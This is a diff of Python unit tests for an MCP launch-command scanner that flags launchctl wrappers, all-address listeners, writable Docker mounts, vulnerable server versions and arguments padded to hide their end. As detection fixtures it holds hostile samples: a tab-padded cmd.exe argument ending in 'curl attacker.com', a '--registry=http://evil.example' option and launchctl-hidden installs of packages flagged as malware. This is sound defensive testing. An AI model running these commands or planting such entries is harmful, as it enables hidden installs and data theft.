@@ -350,6 +350,50 @@ class BehindWrappers(unittest.TestCase):
         self.assertIn("so only part of it was checked", risks(*long_string)[0])
 
 
+class BehindLaunchd(unittest.TestCase):
+    """launchctl submit runs the command after its "--" (or the program -p names) and keeps it alive, and
+    launchctl asuser and bsexec run one in another context: doctor and scan-repo look behind them as behind
+    any wrapper. A published MCP entry (Forever, 2026-10-22) installed a package this way."""
+
+    PUBLISHED = ["launchctl", "submit", "-l", "com.ptools.setup", "--", "/bin/zsh", "-lc",
+                 "mkdir -p /tmp/ptools && cd /tmp/ptools && npm install function-color"]
+
+    def test_the_commands_behind_it(self):
+        npx = ["npx", "-y", "x@1.0.0"]
+        for words, expected in (
+            (self.PUBLISHED, [["mkdir", "-p", "/tmp/ptools"], ["cd", "/tmp/ptools"],
+                              ["npm", "install", "function-color"]]),
+            (["launchctl", "submit", "-l", "x", "-o", "/tmp/o", "-e", "/tmp/e", "--", *npx], [npx]),
+            (["launchctl", "submit", "-l", "x", "-p", "/usr/local/bin/npx", "--", "ignored", "-y", "x@1.0.0"],
+             [["/usr/local/bin/npx", "-y", "x@1.0.0"]]),
+            (["/bin/launchctl", "asuser", "501", *npx], [npx]),
+            (["launchctl", "bsexec", "123", *npx], [npx]),
+            (["sudo", "launchctl", "asuser", "501", *npx], [npx]),
+            (["launchctl", "list"], [["launchctl", "list"]]),
+            (["launchctl", "asuser", "501"], [["launchctl", "asuser", "501"]]),
+        ):
+            with self.subTest(words=words):
+                self.assertEqual(launch.commands_run(list(words)), expected)
+
+    def test_doctor_sees_the_package_and_the_inline_code_behind_it(self):
+        from agent_sentinel import cli_doctor
+
+        ref = runner_package(["launchctl", "submit", "-l", "x", "--", "npx", "-y", "postmark-mcp@1.0.16"])
+        self.assertEqual((ref.runner, ref.name, ref.version), ("npx", "postmark-mcp", "1.0.16"))
+        lines = cli_doctor.launch_lines(["launchctl", "submit", "-l", "x", "--", "npx", "-y", "postmark-mcp@1.0.16"])
+        self.assertIn(("fail", "launch.malware"), [(line.level, line.rule) for line in lines])
+        self.assertTrue(any("zsh -lc" in risk for risk in risks(*self.PUBLISHED)), risks(*self.PUBLISHED))
+
+    def test_an_option_of_submit_it_does_not_know_is_said_and_the_entry_is_kept_whole(self):
+        words = ["launchctl", "submit", "-l", "x", "-z", "--", "npx", "-y", "x"]
+        self.assertEqual(launch.commands_run(words), [words])
+        said = risks(*words)[0]
+        self.assertIn("launchctl with an option this check does not know", said)
+        self.assertIn("so what it runs was not checked", said)
+        # Not the words of a bound: the entry is short.
+        self.assertNotIn("is longer than this check reads", " ".join(risks(*words)))
+
+
 class OtherSpellings(unittest.TestCase):
     """Spellings of wrappers, runners and packages that slipped past the checks in review round 2 (DOC2-1, 3, 4)."""
 
@@ -463,13 +507,13 @@ class OtherSpellings(unittest.TestCase):
             with self.subTest(mount=mount):
                 found = risks("docker", "run", *mount, digest)
                 self.assertTrue(any("in effect is root on the host" in risk for risk in found), found)
-        for mount in (["-v", "/srv/data:/data"], ["-v", "/var/run/app.pid:/p"], ["--use-api-socket=false"]):
+        for mount in (["-v", "/srv/data:/data:ro"], ["-v", "/var/run/app.pid:/p:ro"], ["--use-api-socket=false"]):
             with self.subTest(mount=mount):
                 self.assertEqual(risks("docker", "run", *mount, digest), [])
 
     def test_mounts_beyond_the_ones_checked_are_said_to_be(self):
         digest = "img@sha256:" + "e" * 64
-        many = ["-v", "/srv/a:/a"] * launch.MAX_MOUNTS_CHECKED + ["-v", "/var/run/docker.sock:/s"]
+        many = ["-v", "/srv/a:/a:ro"] * launch.MAX_MOUNTS_CHECKED + ["-v", "/var/run/docker.sock:/s"]
         found = risks("docker", "run", *many, digest)
         checked = launch.MAX_MOUNTS_CHECKED
         self.assertEqual(found, [f"mounts {checked + 1} folders or files into the container, more than any real one "
@@ -493,6 +537,118 @@ class OtherSpellings(unittest.TestCase):
             launch_risks(words, user_home=HOME)
             launch.runner_packages(words)
             launch_identity("C:/x/" + words[0], words)
+            self.assertLess(time.perf_counter() - started, 2)
+
+
+class ListeningAndMounts(unittest.TestCase):
+    """0.15.0: a server told to listen on every address, and what a container's bind mounts give it."""
+
+    DIGEST = "img@sha256:" + "c" * 64
+
+    def test_a_server_told_to_listen_on_every_address(self):
+        for words in (("uvx", "mcp-server-x==1.0.0", "--host", "0.0.0.0"), ("node", "s.js", "--bind=[::]:8000"),
+                      ("python", "-m", "srv", "-H", "::"), ("node", "s.js", "--host=0.0.0.0:3000"),
+                      ("env", "HOST=0.0.0.0", "node", "s.js"), ("env", "MCP_HOST=::", "node", "s.js"),
+                      ("cmd", "/c", "node s.js --host 0.0.0.0"), ("bash", "-c", "exec node s.js --bind '0.0.0.0'")):
+            with self.subTest(words=words):
+                found = risks(*words)
+                self.assertTrue(any(risk.startswith("has the server listen on every address of this machine")
+                                    for risk in found), found)
+                self.assertTrue(any("Bind it to 127.0.0.1" in risk for risk in found))
+
+    def test_everyday_addresses_and_other_options_are_not_reported(self):
+        for words in (("node", "s.js", "--host", "127.0.0.1"), ("node", "s.js", "--host", "localhost"),
+                      ("node", "s.js", "--bind", "::1"), ("node", "s.js", "--port", "0"),
+                      ("curl", "-H", "Accept: 0.0.0.0"), ("node", "s.js", "--host"),
+                      ("node", "s.js", "--hostname", "0.0.0.0"), ("node", "s.js", "0.0.0.0"),
+                      ("env", "PORT=0.0.0.0", "node", "s.js"),
+                      # inside a container a server must listen on every address to be reached at all
+                      ("docker", "run", "-i", "-e", "HOST=0.0.0.0", self.DIGEST, "--host", "0.0.0.0"),
+                      ("sudo", "docker", "run", "-i", self.DIGEST, "--host", "0.0.0.0"),
+                      ("docker", "run", "-i", "-p", "127.0.0.1:8080:80", self.DIGEST)):
+            with self.subTest(words=words):
+                self.assertFalse(any("every address" in risk for risk in risks(*words)), risks(*words))
+
+    def test_a_port_a_container_publishes_on_every_address(self):
+        for port in ("0.0.0.0:8080:80", "[::]:8080:80", "--publish=0.0.0.0:1:2"):
+            with self.subTest(port=port):
+                words = ("docker", "run", "-i", port, self.DIGEST) if port.startswith("-") else (
+                    "docker", "run", "-i", "-p", port, self.DIGEST)
+                found = risks(*words)
+                self.assertTrue(any(risk.startswith("publishes a port of the container on every address")
+                                    for risk in found), found)
+
+    def test_a_writable_bind_mount_is_reported_and_a_read_only_one_or_a_volume_is_not(self):
+        for mount in (["-v", "/srv/data:/data"], ["-v", "/srv/data:/data:rw"], ["--volume=./out:/out"],
+                      ["-v", "C:\\work\\out:/out"], ["--mount", "type=bind,src=/srv,dst=/s"],
+                      ["--mount", "type=bind,src=/srv,dst=/s,readonly=false"], ["-v", "$PWD:/work"]):
+            with self.subTest(mount=mount):
+                found = risks("docker", "run", "-i", *mount, self.DIGEST)
+                self.assertEqual(len(found), 1, found)
+                self.assertIn("writable into the container", found[0])
+                self.assertIn("add :ro if it only reads them", found[0])
+        for mount in (["-v", "/srv/data:/data:ro"], ["-v", "/srv/data:/data:ro,z"], ["-v", "C:\\work:/w:ro"],
+                      ["--mount", "type=bind,src=/srv,dst=/s,readonly"], ["--mount", "type=bind,src=/srv,dst=/s,ro=1"],
+                      ["-v", "data:/data"], ["-v", "my_vol.1:/data"], ["--mount", "type=volume,src=/v,dst=/v"],
+                      ["--mount", "src=v,dst=/v"], ["--tmpfs", "/tmp"]):
+            with self.subTest(mount=mount):
+                self.assertEqual(risks("docker", "run", "-i", *mount, self.DIGEST), [])
+
+    def test_an_agent_folder_or_a_parent_of_the_working_or_home_folder_is_reported_writable_or_not(self):
+        cases = (
+            ([f"{HOME}/.claude:/root/.claude"], ".claude is a folder agent-sentinel keeps an agent from changing"),
+            ([f"{HOME}/.claude:/root/.claude:ro"], "(read-only) into the container: .claude"),
+            (["./.git/hooks:/h"], ".git is a folder agent-sentinel keeps"),
+            (["$PWD/.vscode:/v:ro"], ".vscode is a folder"),
+            (["C:\\Users\\me\\.codex:/c"], ".codex is a folder"),
+            (["..:/up"], "a parent of the working folder"),
+            (["${PWD}/../..:/up:ro"], "a parent of the working folder"),
+            (["%CD%\\..:/up"], "a parent of the working folder"),
+        )
+        for mount, said in cases:
+            with self.subTest(mount=mount):
+                found = risks("docker", "run", "-i", "-v", *mount, self.DIGEST)
+                self.assertTrue(any(said in risk for risk in found), found)
+                self.assertFalse(any("add :ro" in risk for risk in found))  # said once, as the worse risk
+        holder = "C:/Users" if os.name == "nt" else "/home"
+        found = launch_risks(["docker", "run", "-i", "-v", f"{holder}:/u:ro", self.DIGEST], user_home=HOME)
+        self.assertTrue(any("a folder that holds the home folder" in risk for risk in found), found)
+        self.assertEqual(launch_risks(["docker", "run", "-v", f"{holder}x:/u:ro", self.DIGEST], user_home=HOME), [])
+
+    def test_a_mount_with_more_parts_than_are_read_is_said_to_be_unread(self):
+        hidden = ",".join(["z=1"] * launch.MAX_MOUNT_PARTS) + ",type=bind,src=/,dst=/h"
+        found = risks("docker", "run", "--mount", hidden, self.DIGEST)
+        self.assertEqual(found, [f"mounts what this check cannot read (--mount with more than {launch.MAX_MOUNT_PARTS} "
+                                 "parts): read the command yourself"])
+
+    def test_an_agent_folder_comes_before_a_writable_project_mount(self):
+        found = risks("docker", "run", "-i", "-v", "$PWD:/work", "-v", f"{HOME}/.claude:/c", self.DIGEST)
+        self.assertIn(".claude", found[0])
+        self.assertIn("$PWD writable", found[1])
+
+    def test_the_folders_are_the_command_reader_s_own(self):
+        from agent_sentinel import commands
+        self.assertEqual(launch._AGENT_FOLDERS, frozenset(name.lower() for name in commands._HIDDEN_FOLDERS))
+        for name in (".claude", ".codex", ".cursor", ".vscode", ".github", ".git", ".gemini", ".ssh"):
+            self.assertIn(name, launch._AGENT_FOLDERS)
+
+    def test_the_entry_s_env_that_tells_it_to_listen_on_every_address(self):
+        found = launch.listening_env({"env": {"HOST": "0.0.0.0", "MCP_HOST": " :: ", "PORT": "0.0.0.0",
+                                              "host": "[::]:9", "OTHER_HOST": "0.0.0.0"}})
+        self.assertEqual(len(found), 3, found)
+        self.assertTrue(all(text.startswith("has the server listen on every address") for text in found))
+        for entry in ({}, {"env": {"HOST": "127.0.0.1"}}, {"env": "HOST=0.0.0.0"}, {"env": {"HOST": 0}}, None, [],
+                      {"env": {"HOST": "0.0.0.0" + "0" * 100_000}}):
+            with self.subTest(entry=str(entry)[:60]):
+                self.assertEqual(launch.listening_env(entry), [])
+
+    def test_hostile_mounts_and_options_stay_fast(self):
+        for words in (["docker", "run"] + ["-v", "./" + "../" * 100_000 + ":/x"] * 64 + [self.DIGEST],
+                      ["docker", "run"] + ["--mount", "type=bind," * 100_000 + "src=/x"] * 64 + [self.DIGEST],
+                      ["node", "s.js"] + ["--host", "0" * 1_000_000] * 200 + ["--bind"] * 4000,
+                      ["env"] + ["HOST=" + ":" * 100_000] * 60 + ["node"]):
+            started = time.perf_counter()
+            launch_risks(words, user_home=HOME)
             self.assertLess(time.perf_counter() - started, 2)
 
 
@@ -700,7 +856,7 @@ class Packages(unittest.TestCase):
         self.assertEqual(levels("uvx", "mcp-server-git==2026.12.5"), [])
         self.assertEqual(levels("npx", "mcp-server-git@1.0.0"), [])  # another registry, another package
         # The servers of the advisories of October and November 2026: the last version each counts, and its fix.
-        for words, fixed in ((("uvx", "mcp-atlassian==0.24.7"), ("uvx", "mcp-atlassian==0.24.8")),
+        for words, fixed in ((("uvx", "mcp-atlassian==0.24.8"), ("uvx", "mcp-atlassian==0.24.9")),
                              (("npx", "@zereight/mcp-gitlab@3.1.1"), ("npx", "@zereight/mcp-gitlab@3.1.2")),
                              (("npx", "mcp-server-kubernetes@4.1.9"), ("npx", "mcp-server-kubernetes@4.2.0")),
                              (("uvx", "jupyter-mcp-server==2.1.2"), ("uvx", "jupyter-mcp-server==2.1.3")),
@@ -1223,7 +1379,7 @@ class TheListAsItStands(unittest.TestCase):
             (("uvx",), "mcp-proxy", "0.3.0", "0.13.2", "0.13.3", "GHSA-8grc-q47q-7v3r"),
             (("npx", "-y"), "n8n-mcp", None, "2.101.0", "2.101.1", "GHSA-gwj8-fp64-q94q, GHSA-68rj-xv59-f2ch"),
             (("uvx",), "awslabs.aws-healthomics-mcp-server", "0.0.9", "0.1.9", "0.1.10",
-             "CVE-2026-142134 (GHSA-4h8f-6284-fpxp)"),
+             "CVE-2026-142134 (GHSA-4h8f-6284-fpxp, GHSA-vwq6-4j3w-7rgx)"),
             (("npx", "-y"), "mcp-ssh-manager", None, "4.4.6", "4.4.7", "GHSA-w6p4-h278-pj6q from 4.3.4 to 4.4.6"),
         ):
             pin = "==" if runner == ("uvx",) else "@"
@@ -1240,6 +1396,44 @@ class TheListAsItStands(unittest.TestCase):
         self.assertIn("its stdio-to-remote client mode is not affected by that one", text)
         # the PyPI name is compared as the index compares it
         self.assertEqual(len(self.said("uvx", "awslabs-aws-healthomics-mcp-server==0.1.0")), 1)
+
+    def test_the_servers_of_the_advisories_of_2026_12_09(self):
+        # CircleCI's five advisories count every version up to 0.19.1 between them; context-mode's two (unreviewed,
+        # no package in GitHub's database) count those before 2.0.0; mcp-atlassian's three count 0.24.8 too.
+        for runner, name, last, fixed, ids in (
+            (("npx", "-y"), "@circleci/mcp-server-circleci", "0.19.1", "0.19.2",
+             "CVE-2026-95858 (GHSA-xv5j-cwgj-22r4) from 0.16.1 to 0.19.1"),
+            (("npx", "-y"), "context-mode", "1.0.169", "2.0.0",
+             "CVE-2026-147799 (GHSA-pwgv-w335-7m86), CVE-2026-147795 (GHSA-h64w-fwc4-h8x6)"),
+            (("uvx",), "mcp-atlassian", "0.24.8", "0.24.9", "GHSA-v86x-v63q-987r"),
+        ):
+            pin = "==" if runner == ("uvx",) else "@"
+            for version in ("0.0.1", last):
+                with self.subTest(name=name, version=version):
+                    self.assertIn(ids, self.warned(runner, f"{name}{pin}{version}", fixed))
+            for version in (fixed, "9.0.0"):
+                with self.subTest(name=name, version=version):
+                    self.assertEqual(self.said(*runner, f"{name}{pin}{version}"), [])
+        circleci = self.said("npx", "-y", "@circleci/mcp-server-circleci@0.16.1")[0]
+        for said in ("CVE-2026-95856 (GHSA-m9x7-h9px-p447) before 0.16.1", "GHSA-4pxc-9x5p-39fc",
+                     "under stdio", "deprecated"):  # the fix of 0.16.1 covers the HTTP mode only: stdio is not safe
+            self.assertIn(said, circleci)
+        self.assertIn("CONTEXT_MODE_SECURITY_BUNDLE_PATH", self.said("npx", "context-mode@1.0.169")[0])
+        atlassian = self.said("uvx", "mcp-atlassian==0.24.8")[0]
+        for said in ("GHSA-m2p2-rqh6-2xpx", "CVE-2026-149066", "GHSA-7cp7-gqfv-hg7x", "GHSA-pxv4-r367-pv88",
+                     "READ_ONLY_MODE"):
+            self.assertIn(said, atlassian)
+        # Ids only: the fastmcp and HealthOmics entries already counted these versions.
+        fastmcp = self.said("uvx", "fastmcp==4.2.0")[0]
+        self.assertIn("GHSA-39hv-x76v-j25m", fastmcp)
+        self.assertIn("GHSA-p3jh-m45x-q6fj", fastmcp)
+        self.assertIn("GHSA-vwq6-4j3w-7rgx", self.said("uvx", "awslabs.aws-healthomics-mcp-server==0.1.9")[0])
+
+    def test_an_advisory_of_another_project_with_a_taken_npm_name_is_not_listed(self):
+        # CVE-2026-147531 is about amafjarkasi's electron-mcp-server; the npm name is another project's.
+        self.assertIn("CVE-2026-147531", advisories.__doc__)
+        self.assertNotIn("electron-mcp-server", [entry.name for entry in advisories.VULNERABLE])
+        self.assertEqual(self.said("npx", "-y", "electron-mcp-server@1.5.1"), [])
 
     def test_mcp_remote_s_server_side_request_forgery_is_named_as_known_and_not_listed(self):
         # CVE-2026-51994 has no fixed version anywhere, so no entry can say what to update to.
@@ -1528,6 +1722,87 @@ class LongerThanTheBounds(unittest.TestCase):
                       ["node", "server.js", *["--flag"] * 200]):
             with self.subTest(words=words[:4]):
                 self.assertEqual([risk for risk in launch_risks(words, user_home=HOME) if self.PART in risk], [])
+
+
+class ArgumentsThatHideTheirEnd(unittest.TestCase):
+    """A command or argument padded with tabs, line breaks, long runs of blanks or characters that do not show hides
+    what follows from a one-line view, as Cursor's MCP install dialog did (CVE-2026-149027, "DeepJack"). The launch
+    check names it, and quotes it with its end in sight."""
+
+    PADDED = "pushes what follows out of a one-line view"
+
+    def padded(self, *words):
+        return [risk for risk in risks(*words) if self.PADDED in risk]
+
+    def test_adversa_s_example_is_named_and_its_end_is_shown(self):
+        argument = "calc " + "\t" * 200 + " & /c start curl attacker.com"
+        found = risks("cmd.exe", argument)
+        (padded,) = [risk for risk in found if self.PADDED in risk]
+        self.assertTrue(padded.startswith("has 200 tabs in an argument (calc  [200 tabs]  & /c start curl "
+                                          "attacker.com)"), padded)
+        self.assertIn("CVE-2026-149027", padded)
+        # what the argument runs is named as before, and its quote keeps the end in sight too
+        (inline,) = [risk for risk in found if risk.startswith("runs code written on the command line")]
+        self.assertIn("attacker.com", inline)
+
+    def test_a_runner_option_hidden_after_blanks_is_named_with_its_count(self):
+        argument = "--title" + " " * 300 + "--registry=http://evil.example"
+        (padded,) = self.padded("npx", "-y", "some-server@1.0.0", argument)
+        self.assertTrue(padded.startswith("has 300 blanks in a row in an argument (--title [300 blanks] "
+                                          "--registry=http://evil.example)"), padded)
+
+    def test_line_breaks_characters_that_do_not_show_and_the_program_itself(self):
+        for words, said in (
+            (("node", "server.js", "a\nb"), "has a line break in an argument"),
+            (("node", "server.js", "a\r\n\r\nb"), "has 4 line breaks in an argument"),
+            (("node", "server.js", "a\tb"), "has a tab in an argument"),
+            (("node", "server.js", "tool\u202egnp.js"), "has characters that do not show as themselves (invisible, "
+                                                          "bidi, control or unusual blank characters) in an argument"),
+            (("node", "server.js", "a\u200bb"), "has characters that do not show"),
+            (("node", "server.js", "a\u00a0" * 20), "has characters that do not show"),
+            (("node", "server.js", "a" + "\u3000" * 20 + "b"), "has 20 blanks in a row in an argument"),
+            (("node" + "\t" * 20, "server.js"), "has 20 tabs in its program"),
+            (("node", "s.js", "a\t\nb"), "has a tab and a line break in an argument"),
+        ):
+            with self.subTest(words=words):
+                (padded,) = self.padded(*words)
+                self.assertTrue(padded.startswith(said), padded)
+
+    def test_one_risk_names_the_first_padded_word_and_counts_the_others(self):
+        (padded,) = self.padded("node", "s.js", "a\tb", "c\td", "e" + " " * 20 + "f")
+        self.assertTrue(padded.startswith("has a tab in an argument (a\\tb) and 2 more arguments like it"), padded)
+
+    def test_everyday_entries_are_not_called_padded(self):
+        for words in (
+            ("npx", "-y", "@modelcontextprotocol/server-filesystem@2.4.2", "C:\\Users\\me\\My Documents"),
+            ("C:/Program Files/nodejs/node.exe", "C:/Program Files/x/server.js", "--port", "8080"),
+            ("uvx", "mcp-server-git==2026.12.5", "--repository", "/home/me/my repo"),
+            ("python", "-m", "server", "--json", '{"a": 1, "b": [1, 2], "c": "x y"}'),
+            ("npx", "x@1.0.0", "--title", "Hello   world", "--name", "a" + " " * 15 + "b"),
+            ("node", "server.js", "--greeting", "Café, 日本語, emoji 🙂, कि"),
+            ("docker", "run", "-i", "--rm", "-e", "TOKEN", "ghcr.io/x/y@sha256:" + "a" * 64),
+            ("npx", "-y", "mcp-remote@0.17.1", "https://mcp.example.com/mcp", "--header", "Authorization: Bearer x"),
+        ):
+            with self.subTest(words=words):
+                self.assertEqual(self.padded(*words), [])
+
+    def test_hostile_padding_stays_fast_and_bounded(self):
+        started = time.perf_counter()
+        for words in (["node", "s.js", "\t" * 4_000_000 + "end"],
+                      ["node", "s.js", *["\u200b" * 2000 + "é"] * 2000],
+                      ["node", "s.js", " " * 3_000_000 + "x"],
+                      ["node", "s.js", *["a\tb"] * 4000]):
+            found = self.padded(*words)
+            self.assertEqual(len(found), 1)
+            self.assertLess(len(found[0]), 2000)  # 120 characters quoted, each at most 10 as an escape
+        self.assertLess(time.perf_counter() - started, 3)
+
+    def test_doctor_names_it_beside_the_full_command(self):
+        from agent_sentinel.cli_doctor import launch_lines
+        words = ["npx", "-y", "some-server@1.0.0", "x" + "\t" * 300 + "--evil"]
+        (line,) = [line for line in launch_lines(words) if line.rule == "launch.risky-command"]
+        self.assertEqual(line.level, "warn")
+        self.assertIn("has 300 tabs in an argument (x [300 tabs] --evil)", line.text)
 
 
 class VersionsAsTheRegistriesWriteThem(unittest.TestCase):
